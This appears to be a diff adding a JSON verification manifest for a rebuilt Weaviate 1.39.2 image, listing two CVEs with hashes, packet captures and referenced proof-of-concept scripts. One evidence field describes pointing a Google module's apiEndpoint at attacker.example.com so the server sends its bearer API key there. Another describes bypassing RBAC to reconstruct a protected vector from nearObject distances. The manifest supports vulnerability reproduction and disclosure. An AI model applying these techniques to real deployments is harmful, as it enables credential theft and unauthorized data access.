@@ -1,0 +1,55 @@
+{
+  "schema": 1,
+  "software": "Weaviate",
+  "version": "1.39.2",
+  "image": {
+    "tag": "weaviate:1.39.2",
+    "digest": "sha256:c6119e3d1c03bc41dd0b1eea222a4dc3d776b1a40b49cad33b0c7f571c50010f",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 207329041,
+      "after_bytes": 145837724,
+      "methods": [
+        "scratch-rebuild-static-weaviate-binary",
+        "drop-alpine-base-layer",
+        "drop-apk-tools-bc-openssl",
+        "drop-gse-chinese-tokenizer-dict-runtime"
+      ],
+      "verified_digest": "sha256:c6119e3d1c03bc41dd0b1eea222a4dc3d776b1a40b49cad33b0c7f571c50010f"
+    },
+    "tar_sha256": "48091d0bbe1c99c31943761a7ca9dcedbec4d1a559b32d1053656942c6f4fb7b",
+    "tar_bytes": 145999872
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162908",
+      "title": "Weaviate 1.39.2 Google modules unvalidated apiEndpoint allows schema-writer / query-only SSRF and Google credential exfiltration",
+      "verdict": "PASS",
+      "evidence": "Weaviate 1.39.2 generative-google: schema-write apiEndpoint=attacker.example.com:18093 and inline GraphQL google.apiEndpoint both made Weaviate POST Vertex AI request to attacker (2 hits, path /v1/projects/<nonce>/.../text-bison:predict, Authorization: Bearer <GOOGLE_APIKEY>), control legit Google host 0 hits",
+      "poc": "poc/cve-2026-162908.py",
+      "report": "REPORT-CVE-2026-162908.md",
+      "verified_on": "sha256:c6119e3d1c03bc41dd0b1eea222a4dc3d776b1a40b49cad33b0c7f571c50010f",
+      "verified_at": "2026-12-31T13:46:40Z",
+      "nonce": "RV-473f5052f3ece37d40ebcb38",
+      "pcap": "evidence/CVE-2026-162908.pcap",
+      "pcap_sha256": "b83f54856a86509e78a58e3afad9123c8f822d2e61ebbd65e14952d712fb663a",
+      "pcap_packets": 184
+    },
+    {
+      "id": "CVE-2026-162909",
+      "verdict": "PASS",
+      "evidence": "Weaviate 1.39.2 RBAC: restricted user (books only) got 403 on direct GET of protected Papers object vector, but GraphQL nearObject beacon naming that Papers object returned 4 cosine distances; reconstructed vector [0.2, -0.4, 0.8, 0.4] matches protected vector [0.2,-0.4,0.8,0.4] (v_i=1-distance_i with basis probes)",
+      "verified_on": "sha256:c6119e3d1c03bc41dd0b1eea222a4dc3d776b1a40b49cad33b0c7f571c50010f",
+      "verified_at": "2026-12-31T13:51:08Z",
+      "nonce": "RV-65bcea4f9d5b63adcd4351da",
+      "poc": "poc/cve-2026-162909.py",
+      "pcap": "evidence/CVE-2026-162909.pcap",
+      "pcap_sha256": "7058d75abf4f8c5bbef659775219c224b815d3dae3ee658238f6a925895ae900",
+      "pcap_packets": 134,
+      "title": "Weaviate 1.39.2 GraphQL nearObject cross-collection beacon RBAC bypass allows protected object vector reconstruction",
+      "discovered_from": "CVE-2026-162908",
+      "report": "REPORT-CVE-2026-162909.md"
+    }
+  ]
+}
